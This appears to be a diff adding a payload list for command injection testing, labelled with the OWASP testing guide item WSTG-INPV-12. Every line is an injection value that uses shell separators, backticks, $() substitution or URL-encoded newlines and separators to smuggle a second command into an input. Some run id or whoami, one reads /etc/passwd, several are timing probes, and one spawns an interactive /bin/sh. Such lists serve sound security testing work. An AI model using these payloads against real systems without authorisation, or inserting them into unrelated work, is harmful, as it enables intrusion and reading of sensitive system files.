@@ -1,0 +1,36 @@
+# Command Injection Payloads - WSTG-INPV-12
+;id
+;whoami
+;cat /etc/passwd
+|id
+|whoami
+||id
+||whoami
+`id`
+`whoami`
+$(id)
+$(whoami)
+;id;
+;ls -la
+;dir
+;ipconfig
+;ifconfig
+& id
+& whoami
+&& id
+&& whoami
+| id
+| whoami
+; ping -c 1 127.0.0.1
+& ping -n 1 127.0.0.1
+; sleep 3
+| sleep 3
+`sleep 3`
+$(sleep 3)
+;sleep 3;
+\n/bin/sh -i
+%0a id
+%0d%0a id
+%3b id
+%7c id
+%26 id
